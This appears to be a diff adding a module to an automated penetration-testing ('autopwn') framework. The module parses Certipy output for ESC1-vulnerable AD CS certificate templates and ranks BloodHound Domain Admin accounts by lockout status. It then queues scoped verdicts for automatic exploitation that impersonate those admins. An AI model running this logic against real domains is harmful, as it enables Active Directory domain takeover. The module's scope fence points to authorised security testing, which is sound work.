@@ -1,0 +1,157 @@
+"""Bind observed ESC1 templates and CAs to BloodHound DA users for autopwn."""
+from __future__ import annotations
+
+import re
+
+from . import discovery, probes
+from .bloodhound_rank import BloodHoundRanker
+from .executors import get_executor
+from .findings import NormalizedFinding
+
+
+_FIELD = re.compile(r"^\s*([^:]+?)\s*:\s*(.*?)\s*$")
+
+
+def _account_priority(ctx, principal, admission):
+    """Prefer a currently zero-lockout DA; retain unknown/nonzero as fallback."""
+    safe = re.sub(r"([\\()*\x00])", lambda m: f"\\{ord(m[1]):02x}", principal)
+    admission.check()
+    try:
+        result = probes._ldap_query(
+            ctx, f"(sAMAccountName={safe})",
+            ["sAMAccountName", "userAccountControl", "lockoutTime"])
+    except Exception:
+        return 1
+    admission.check()
+    output = probes._text(result)
+    if (result.returncode != 0 or probes._tool_errored(result)
+            or not re.search(r"Response for object", output, re.I)):
+        return 1
+    try:
+        uac = int(probes._extract_attr(output, "userAccountControl") or "")
+        lockout = int(probes._extract_attr(output, "lockoutTime") or "-1")
+    except ValueError:
+        return 1
+    if uac & 2:  # ACCOUNTDISABLE: no PKINIT route through this principal.
+        return 3
+    return 0 if lockout == 0 else 2 if lockout > 0 else 1
+
+
+def parse_esc1(text):
+    """Return confirmed ``(template, CA, CA DNS)`` tuples from Certipy find.
+
+    Template names alone are not evidence. Require the explicit ESC1 finding
+    within that template block and an issuing CA whose DNS appeared in the CA
+    section. The raw tool output stays in memory and is never audited.
+    """
+    authorities = {}
+    templates = []
+    section = ""
+    ca = None
+    template = None
+    issuers = []
+    vulnerable = False
+
+    def finish_template():
+        if template and vulnerable:
+            for issuer in issuers:
+                dns = authorities.get(issuer.casefold())
+                if dns:
+                    templates.append((template, issuer, dns))
+
+    for line in (text or "").splitlines():
+        heading = line.strip()
+        if heading == "Certificate Authorities":
+            finish_template()
+            section, template, issuers, vulnerable = "ca", None, [], False
+            continue
+        if heading == "Certificate Templates":
+            finish_template()
+            section, template, issuers, vulnerable = "template", None, [], False
+            continue
+        match = _FIELD.match(line)
+        if not match:
+            continue
+        name, value = match[1].strip().casefold(), match[2].strip()
+        if section == "ca":
+            if name == "ca name":
+                ca = value
+            elif name == "dns name" and ca and value:
+                authorities[ca.casefold()] = value.rstrip('.').lower()
+        elif section == "template":
+            if name == "template name":
+                finish_template()
+                template, issuers, vulnerable = value, [], False
+            elif name == "certificate authorities":
+                issuers = [item.strip() for item in value.split(',') if item.strip()]
+            elif name == "esc1" and value:
+                vulnerable = True
+    finish_template()
+    return list(dict.fromkeys(templates))
+
+
+def project_esc1_verdicts(ctx, graph, cfg, fence, params, admission, limit=8):
+    """Produce only fully observed, in-fence ESC1 candidates for current user."""
+    if not cfg.username or graph is None:
+        return []
+    ranker = BloodHoundRanker(graph, cfg.domain)
+    # Preserve collector order among DA members; it is the stable tie-breaker
+    # for equally short (zero-hop) identities. Leave the built-in account last.
+    da_users = list(dict.fromkeys(
+        node.label.split('@', 1)[0].lower()
+        for node in ranker.users.values() if ranker._is_da(node.id)))
+    da_users.sort(key=lambda name: name == "administrator")
+    operator = params.get("ADCS-ESC1") or {}
+    if not isinstance(operator, dict):
+        return []
+    if operator.get("impersonate"):
+        da_users = [name for name in da_users
+                    if name.casefold() == str(operator["impersonate"]).casefold()]
+    if not da_users:
+        return []
+    admission.check()
+    probe_ctx = discovery._probe_ctx(ctx, 30)
+    try:
+        result = probes._certipy_find(probe_ctx, vulnerable=True)
+    except Exception:
+        return []
+    admission.check()
+    if result.returncode != 0 or probes._tool_errored(result):
+        return []
+    observed = parse_esc1(probes._text(result))
+    priorities = {name: _account_priority(probe_ctx, name, admission)
+                  for name in da_users}
+    da_users.sort(key=lambda name: (priorities[name], name == "administrator"))
+    da_users = [name for name in da_users if priorities[name] != 3]
+    executor = get_executor("ADCS-ESC1")
+    if executor is None:
+        return []
+    out = []
+    for template, ca, ca_host in observed:
+        if (not fence.contains(ca_host)
+                or any(operator.get(key) and str(operator[key]).casefold() != value.casefold()
+                       for key, value in (("template", template), ("ca", ca),
+                                          ("ca_host", ca_host)))):
+            continue
+        for principal in da_users:
+            if len(out) >= limit:
+                return out
+            target_host = operator.get("target_host") or ca_host
+            if not fence.contains(target_host):
+                continue
+            bound = {"template": template, "ca": ca, "ca_host": ca_host,
+                     "target_host": target_host, "impersonate": principal,
+                     "ldap_scheme": operator.get("ldap_scheme", "ldap")}
+            entity = {"template": template, "ca": ca, "ca_host": ca_host}
+            finding = NormalizedFinding(
+                source={}, finding_id="autopwn-observed-esc1", host=ca_host,
+                technique="ADCS-ESC1", technique_class=executor.technique_class,
+                entity=entity)
+            verdict = discovery._make_verdict(
+                ctx, finding, True, False, "observed_esc1_template_and_ca",
+                {"esc1_confirmed": True}, True, {**operator, **bound})
+            verdict.candidate_params = bound
+            verdict.entity = entity
+            if verdict.eligible_for_autoexploit:
+                out.append(verdict)
+    return out
